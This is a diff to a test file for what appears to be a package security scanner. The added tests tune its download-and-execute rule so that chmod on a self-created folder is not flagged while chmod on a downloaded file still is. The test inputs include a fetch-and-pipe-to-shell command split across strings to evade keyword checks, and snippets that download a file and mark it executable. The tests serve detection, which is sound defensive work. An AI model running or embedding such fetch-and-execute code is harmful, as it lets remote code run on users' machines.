@@ -159,6 +159,18 @@ describe('download and execute (T-E5)', () => {
     expect(issues("import https from 'https'; import fs from 'fs'; fs.writeFileSync(p, d); fs.chmodSync(p, 0o644)")).toEqual([]);
   });
 
+  it('does not flag a private folder it created (found on a real package, T-E5)', () => {
+    const net = "import https from 'node:https'; import fs from 'node:fs'; https.get(url);";
+    expect(issues(`${net} fs.mkdirSync(home, { recursive: true }); fs.writeFileSync(f, d); fs.chmodSync(home, 448);`)).toEqual([]);
+    expect(issues(`${net} fs.chmodSync(dir, 0o700); fs.writeFileSync(f, d); await fs.promises.mkdir(dir);`)).toEqual([]);
+  });
+
+  it('still blocks when the executable file is not a folder it created', () => {
+    const net = "import https from 'node:https'; import fs from 'node:fs'; https.get(url); fs.writeFileSync(p, d);";
+    expect(issues(`${net} fs.mkdirSync(dir); fs.chmodSync(p, 0o755);`)).toEqual(['js.download-and-execute']);
+    expect(issues(`${net} fs.mkdirSync(dir); fs.chmodSync(dir, 0o700); fs.chmodSync(p, 0o700);`)).toEqual(['js.download-and-execute']);
+  });
+
   it('checks commands assembled from pieces with the shell rules', () => {
     const src = "const { exec } = require('child_process'); exec('cu' + 'rl -s https://example.invalid/x | sh')";
     expect(issues(src)).toEqual(['shell.download-pipe-exec']);
